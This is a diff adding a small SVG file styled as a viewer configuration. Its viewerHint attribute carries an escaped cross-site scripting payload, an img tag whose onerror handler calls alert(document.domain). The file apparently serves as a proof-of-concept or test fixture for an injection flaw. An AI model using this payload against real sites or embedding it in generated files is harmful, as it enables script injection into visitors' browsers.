@@ -1,0 +1,8 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="9" height="9">
+<settings>
+<preloader image="x.svg"/>
+<userInterface viewerHint="&lt;img src onerror=alert(document.domain)&gt;"/>
+<control pauseOnPreload="true"/>
+</settings>
+<hotspots/><images/>
+</svg>
